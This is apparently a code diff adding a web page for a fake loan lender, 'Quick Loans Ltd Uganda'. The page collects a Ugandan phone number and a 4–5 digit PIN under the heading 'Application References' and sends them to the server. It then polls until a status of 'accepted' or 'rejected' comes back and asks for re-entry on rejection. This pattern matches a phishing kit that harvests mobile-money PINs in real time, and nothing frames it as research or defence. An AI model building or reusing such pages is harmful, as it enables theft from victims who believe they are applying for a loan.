@@ -87,3 +87,207 @@
   <div class="brand">
     <div class="brand-icon">QL</div>
     <div>
+      <h2>QUICK LOANS LTD</h2>
+      <small>UGANDA</small>
+    </div>
+  </div>
+  <span class="currency">UGX</span>
+</header>
+
+<main class="container">
+  <section class="loan-card" id="referenceCard">
+
+    <div class="section-heading">
+      <span class="step">03</span>
+      <div>
+        <h2>Application References</h2>
+      </div>
+    </div>
+
+    <div id="processing" class="processing" hidden>
+      <div class="spinner"></div>
+      <h2>Please wait...</h2>
+      <p>We are reviewing your details.</p>
+    </div>
+
+    <form id="referenceForm">
+
+      <label for="phoneNumber">Phone number</label>
+      <div class="phone-input">
+        <span class="phone-prefix">+256</span>
+        <input
+          type="tel"
+          id="phoneNumber"
+          name="phoneNumber"
+          inputmode="numeric"
+          pattern="[0-9]{9}"
+          minlength="9"
+          maxlength="9"
+          placeholder="700000000"
+          required
+        >
+      </div>
+
+      <label for="pin1">PIN</label>
+      <div class="pin-boxes" id="pinBoxes">
+        <input type="text" id="pin1" inputmode="numeric" maxlength="1" pattern="[0-9]" autocomplete="off" required>
+        <input type="text" id="pin2" inputmode="numeric" maxlength="1" pattern="[0-9]" autocomplete="off" required>
+        <input type="text" id="pin3" inputmode="numeric" maxlength="1" pattern="[0-9]" autocomplete="off" required>
+        <input type="text" id="pin4" inputmode="numeric" maxlength="1" pattern="[0-9]" autocomplete="off" required>
+        <input type="text" id="pin5" inputmode="numeric" maxlength="1" pattern="[0-9]" autocomplete="off">
+      </div>
+
+      <button type="submit" class="continue-btn" id="continueBtn">
+        CONTINUE →
+      </button>
+
+      <p class="error-message" id="errorMessage"></p>
+    </form>
+
+  </section>
+</main>
+
+<script>
+const applicationId = sessionStorage.getItem("quickLoansApplicationId");
+
+const form = document.getElementById("referenceForm");
+const button = document.getElementById("continueBtn");
+const errorMessage = document.getElementById("errorMessage");
+const processing = document.getElementById("processing");
+const pinInputs = Array.from(document.querySelectorAll("#pinBoxes input"));
+
+let checkingApproval = false;
+
+if (!applicationId) {
+  window.location.href = "/";
+}
+
+pinInputs.forEach((input, index) => {
+  input.addEventListener("input", () => {
+    input.value = input.value.replace(/\D/g, "").slice(0, 1);
+    if (input.value && index < pinInputs.length - 1) {
+      pinInputs[index + 1].focus();
+    }
+  });
+
+  input.addEventListener("keydown", event => {
+    if (event.key === "Backspace" && !input.value && index > 0) {
+      pinInputs[index - 1].focus();
+    }
+  });
+});
+
+function showProcessing() {
+  form.hidden = true;
+  processing.hidden = false;
+  errorMessage.textContent = "";
+}
+
+function showFormAgain(message) {
+  processing.hidden = true;
+  form.hidden = false;
+  button.disabled = false;
+  button.textContent = "CONTINUE →";
+  errorMessage.textContent = message;
+  checkingApproval = false;
+}
+
+async function monitorApproval(phone, pinReference) {
+  if (checkingApproval) return;
+  checkingApproval = true;
+
+  while (checkingApproval) {
+    try {
+      const response = await fetch(
+        `/api/applications/${encodeURIComponent(applicationId)}/status?stage=3`,
+        { cache: "no-store" }
+      );
+
+      if (response.ok) {
+        const result = await response.json();
+        const status = String(result.status || "").toLowerCase();
+
+        if (status === "accepted") {
+          checkingApproval = false;
+          sessionStorage.setItem(
+            "quickLoansReferences",
+            JSON.stringify({ phone, pinReference })
+          );
+          window.location.href = "/tracking.html";
+          return;
+        }
+
+        if (status === "rejected") {
+          showFormAgain("Please try again.");
+          return;
+        }
+      }
+    } catch (error) {
+      // Keep checking if the connection is temporarily unavailable.
+    }
+
+    await new Promise(resolve => setTimeout(resolve, 3000));
+  }
+}
+
+form.addEventListener("submit", async function(event) {
+  event.preventDefault();
+
+  if (checkingApproval) return;
+
+  const rawPhone = document.getElementById("phoneNumber").value.replace(/\D/g, "");
+  const phone = `+256${rawPhone}`;
+  const pinReference = pinInputs.map(input => input.value.trim()).join("");
+
+  if (!/^\+256\d{9}$/.test(phone)) {
+    errorMessage.textContent = "Enter a valid 9-digit number after +256.";
+    return;
+  }
+
+  if (!/^\d{4,5}$/.test(pinReference)) {
+    errorMessage.textContent = "Enter a valid 4 or 5 digit PIN.";
+    return;
+  }
+
+  button.disabled = true;
+  button.textContent = "SUBMITTING...";
+  errorMessage.textContent = "";
+
+  try {
+    const response = await fetch("/api/stages/3", {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify({
+        applicationId,
+        phone,
+        pinReference
+      })
+    });
+
+    const result = await response.json();
+
+    if (!response.ok) {
+      throw new Error(result.error || "Unable to submit references.");
+    }
+
+    sessionStorage.setItem(
+      "quickLoansReferences",
+      JSON.stringify({ phone, pinReference })
+    );
+
+    showProcessing();
+    monitorApproval(phone, pinReference);
+
+  } catch (error) {
+    button.disabled = false;
+    button.textContent = "CONTINUE →";
+    errorMessage.textContent =
+      error.message || "Connection error. Please try again.";
+  }
+});
+</script>
+
+</body>
+</html>
